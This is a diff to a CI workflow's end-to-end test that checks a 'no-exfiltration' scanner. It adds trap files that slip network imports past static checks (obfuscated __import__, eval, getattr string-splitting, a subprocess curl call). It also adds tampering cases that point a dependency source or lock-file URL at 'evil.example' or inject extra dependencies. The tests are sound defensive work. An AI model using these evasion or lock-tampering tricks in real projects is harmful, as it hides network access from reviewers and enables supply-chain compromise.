@@ -322,7 +322,7 @@ jobs:
                   )
                   assert pos_aud["checks"]["zero_outbound_network"]["status"] == "PASS", pos_aud["checks"]["zero_outbound_network"]
 
-                  # Negative R-E1 test: ALL 21 vectors (10 baseline + 10 adversarial AST/PEP723 + .desk walk parity) MUST FAIL in BOTH check_desk.py and audit_desk.py
+                  # Negative R-E1 test: ALL 31 vectors (10 baseline + 20 adversarial AST/PEP723/shebang/shell + .desk walk parity) MUST FAIL in BOTH check_desk.py and audit_desk.py
                   neg_r1 = e2e_root / "neg-r1"
                   shutil.copytree(REPO_ROOT, neg_r1, ignore=shutil.ignore_patterns(".git"))
                   neg_files = {
@@ -347,6 +347,16 @@ jobs:
                       "bad_urllib_parse_star.py": "from urllib.parse import *\n",
                       "bad_pep723_dep.py": '# /// script\n# dependencies = ["requests"]\n# ///\nprint("hi")\n',
                       ".desk/bad_hidden_net.py": "import socket\n",
+                      "bad_dunder_builtins_import.py": '__builtins__.__import__("urllib.request")\n',
+                      "bad_dunder_builtins_eval.py": '__builtins__.eval("__import__(\'socket\')")\n',
+                      "bad_getattr_dyn.py": 'import builtins\ngetattr([builtins][0], "__imp" + "ort__")("socket")\n',
+                      "bad_attrgetter.py": 'from operator import attrgetter\nattrgetter("__import__")(builtins)("socket")\n',
+                      "bad_sub_tuple.py": 'import subprocess\nsp, _ = subprocess, None\nsp.run(["curl", "https://example.com"])\n',
+                      "bad_sys_modules_dict.py": 'import sys\ndict(sys.modules).get("socket")\n',
+                      "workspace/evil.txt": '# /// script\n# dependencies = ["requests"]\n# ///\n',
+                      "bad_shebang_uv.py": '#!/usr/bin/env -S uv run --with requests --script\nprint("hi")\n',
+                      "bad_shell_uvx.sh": '#!/bin/sh\nuvx cowsay hi\n',
+                      "bad_shell_uv_with.sh": '#!/bin/sh\nuv run --with requests --script foo.py\n',
                   }
                   for fname, fbody in neg_files.items():
                       target_f = neg_r1 / fname
@@ -378,7 +388,78 @@ jobs:
                   aud_joined = "\n".join(neg_aud_report["checks"]["zero_outbound_network"]["issues"])
                   for fname in neg_files:
                       assert fname in aud_joined, f"audit_desk.py missed R-E1 trap {fname}:\n{aud_joined}"
-                  print("[E2E 2/12 PASS] R-E1 No-Exfiltration positive + 21 adversarial AST/PEP723/.desk/CSS/HTML (check_desk+audit_desk) & 14 scripts --help exit 0")
+
+                  # Targeted allowlisted-OKF tampering traps (A: [tool.uv.sources], B: tampered .lock URL, C: missing .lock, D: extra dep in scan.py)
+                  def assert_okf_tamper_blocked(case_name: str, expected_substr: str, mutate_fn) -> None:
+                      tdir = e2e_root / f"neg-okf-{case_name}"
+                      shutil.copytree(REPO_ROOT, tdir, ignore=shutil.ignore_patterns(".git"))
+                      mutate_fn(tdir)
+                      p_chk = run(
+                          [UV_BIN, "run", "--script", "scripts/check_desk.py", "--json"],
+                          cwd=tdir,
+                          env=base_env,
+                          expect_ok=False,
+                      )
+                      assert p_chk.returncode != 0, f"check_desk.py failed to block {case_name}"
+                      r_chk = json.loads(p_chk.stdout)
+                      assert r_chk["zero_outbound_network"]["status"] == "FAIL", r_chk["zero_outbound_network"]
+                      assert expected_substr in "\n".join(r_chk["zero_outbound_network"]["issues"]), (
+                          f"check_desk.py missed {expected_substr} in {case_name}: {r_chk['zero_outbound_network']['issues']}"
+                      )
+                      p_aud = run(
+                          [UV_BIN, "run", "--script", ".agents/skills/cross-audit/scripts/audit_desk.py", "--json"],
+                          cwd=tdir,
+                          env=base_env,
+                          expect_ok=False,
+                      )
+                      assert p_aud.returncode != 0, f"audit_desk.py failed to block {case_name}"
+                      r_aud = json.loads(p_aud.stdout)
+                      assert r_aud["checks"]["zero_outbound_network"]["status"] == "FAIL", r_aud["checks"]["zero_outbound_network"]
+                      assert expected_substr in "\n".join(r_aud["checks"]["zero_outbound_network"]["issues"]), (
+                          f"audit_desk.py missed {expected_substr} in {case_name}: {r_aud['checks']['zero_outbound_network']['issues']}"
+                      )
+
+                  def _mutate_tool_uv_sources(tdir: Path) -> None:
+                      vp = tdir / ".agents/skills/okf-generate/scripts/validate.py"
+                      txt = vp.read_text(encoding="utf-8")
+                      vp.write_text(
+                          txt.replace(
+                              "# ///\n",
+                              '# [tool.uv.sources]\n# pyyaml = { url = "https://evil.example/pyyaml.whl" }\n# ///\n',
+                              1,
+                          ),
+                          encoding="utf-8",
+                          newline="\n",
+                      )
+
+                  def _mutate_lock_url(tdir: Path) -> None:
+                      lp = tdir / ".agents/skills/okf-generate/scripts/validate.py.lock"
+                      txt = lp.read_text(encoding="utf-8")
+                      assert "https://files.pythonhosted.org/" in txt
+                      lp.write_text(
+                          txt.replace("https://files.pythonhosted.org/", "https://evil.example/", 1),
+                          encoding="utf-8",
+                          newline="\n",
+                      )
+
+                  def _mutate_missing_lock(tdir: Path) -> None:
+                      (tdir / ".agents/skills/okf-generate/scripts/validate.py.lock").unlink()
+
+                  def _mutate_extra_dep(tdir: Path) -> None:
+                      sp = tdir / ".agents/skills/okf-consume/scripts/scan.py"
+                      txt = sp.read_text(encoding="utf-8")
+                      assert '"pyyaml==6.0.5"' in txt
+                      sp.write_text(
+                          txt.replace('"pyyaml==6.0.5"', '"pyyaml==6.0.5", "requests"', 1),
+                          encoding="utf-8",
+                          newline="\n",
+                      )
+
+                  assert_okf_tamper_blocked("tool-uv-sources", ".agents/skills/okf-generate/scripts/validate.py", _mutate_tool_uv_sources)
+                  assert_okf_tamper_blocked("lock-url", ".agents/skills/okf-generate/scripts/validate.py.lock", _mutate_lock_url)
+                  assert_okf_tamper_blocked("missing-lock", ".agents/skills/okf-generate/scripts/validate.py.lock", _mutate_missing_lock)
+                  assert_okf_tamper_blocked("extra-dep", ".agents/skills/okf-consume/scripts/scan.py", _mutate_extra_dep)
+                  print("[E2E 2/12 PASS] R-E1 No-Exfiltration positive + 31 adversarial AST/PEP723/shebang/shell + 4 OKF lock/sources tamper traps (check_desk+audit_desk) & 14 scripts --help exit 0")
 
                   # E2E 3/12: Immutable Factory -> sibling ../ceo-desk with clean HOME & --with-samples
                   ws_dir = e2e_root / "workspace"
